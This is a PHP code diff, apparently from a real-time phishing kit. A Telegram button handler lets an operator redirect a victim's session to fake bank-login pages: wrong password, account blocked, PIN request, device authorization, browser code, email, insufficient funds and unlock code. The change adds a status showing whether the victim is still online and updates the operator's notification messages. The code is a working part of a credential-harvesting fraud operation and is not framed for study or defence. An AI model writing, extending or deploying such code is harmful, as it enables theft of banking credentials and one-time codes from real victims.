@@ -39,15 +39,19 @@ $s['chat_id'] = $chatId;
 if ($msgId) {
     $s['message_id'] = $msgId;
 }
+
+// Al tocar el botón se evalúa y muestra si el usuario está en línea o desconectado
+$enLinea = estaEnLinea($s);
+$s['estado_conexion'] = $enLinea ? '🟢 Activo' : '⚪ Desconectado';
 $s['error'] = false;
-$aviso = 'Actualizado';
+$aviso = $enLinea ? 'Usuario en línea' : 'Usuario desconectado';
 
 switch ($accion) {
     case 'no_existe':
         $s['estado'] = '🚫 Usuario no existe';
         $s['destino'] = 'login_no_existe';
         $s['error'] = true;
-        $aviso = 'Estado: Usuario no existe';
+        $aviso = "Usuario no existe ({$s['estado_conexion']})";
         break;
 
     case 'pass_err':
@@ -58,69 +62,69 @@ switch ($accion) {
             $s['estado'] = '🔒 Usuario bloqueado (3/3)';
             $s['destino'] = 'bloqueado';
             $s['error'] = true;
-            $aviso = 'Estado: Usuario bloqueado';
+            $aviso = "Usuario bloqueado ({$s['estado_conexion']})";
         } else {
             $restantes = 3 - $intentos;
             $s['estado'] = "🔑 Clave errónea ({$intentos}/3)";
             $s['destino'] = 'login_pass_err';
             $s['error'] = true;
-            $aviso = "Estado: Clave errónea (restan {$restantes})";
+            $aviso = "Clave errónea, restan {$restantes} ({$s['estado_conexion']})";
         }
         break;
 
     case 'pin':
         $s['estado'] = '🔢 Solicitando PIN';
         $s['destino'] = 'pin';
-        $aviso = 'Estado: Solicitando PIN';
+        $aviso = "Solicitando PIN ({$s['estado_conexion']})";
         break;
 
     case 'pin_err':
         $s['estado'] = '❌ PIN incorrecto';
         $s['destino'] = 'pin_err';
         $s['error'] = true;
-        $aviso = 'Estado: PIN incorrecto';
+        $aviso = "PIN incorrecto ({$s['estado_conexion']})";
         break;
 
     case 'dev_ok':
         $s['estado'] = '✅ Dispositivo autorizado';
         $s['destino'] = 'dispositivo_ok';
-        $aviso = 'Estado: Dispositivo autorizado';
+        $aviso = "Dispositivo autorizado ({$s['estado_conexion']})";
         break;
 
     case 'dev_err':
         $s['estado'] = '⛔ Dispositivo no autorizado';
         $s['destino'] = 'dispositivo_err';
         $s['error'] = true;
-        $aviso = 'Estado: Dispositivo no autorizado';
+        $aviso = "Dispositivo no autorizado ({$s['estado_conexion']})";
         break;
 
     case 'nav_code':
         $s['estado'] = '🌐 Solicitando código de navegador';
         $s['destino'] = 'navegador';
-        $aviso = 'Estado: Solicitando código de navegador';
+        $aviso = "Código navegador ({$s['estado_conexion']})";
         break;
 
     case 'arroba':
         $s['estado'] = '📧 Solicitando @';
         $s['destino'] = 'arroba';
-        $aviso = 'Estado: Solicitando @';
+        $aviso = "Solicitando @ ({$s['estado_conexion']})";
         break;
 
     case 'fondos_insuf':
         $s['estado'] = '💰 Fondos insuficientes';
         $s['destino'] = 'login_fondos_insuf';
         $s['error'] = true;
-        $aviso = 'Estado: Fondos insuficientes';
+        $aviso = "Fondos insuficientes ({$s['estado_conexion']})";
         break;
 
     case 'desbloquear':
         $s['estado'] = '🔓 Solicitando código de desbloqueo';
         $s['destino'] = 'desbloquear';
-        $aviso = 'Estado: Solicitando código de desbloqueo';
+        $aviso = "Desbloquear ({$s['estado_conexion']})";
         break;
 }
 
-reenviarTarjetaTelegram($sid, $s);
+actualizarTarjetaTelegram($sid, $s, false);
 guardarSesiones($sesiones);
 
 telegramRequest('answerCallbackQuery', [
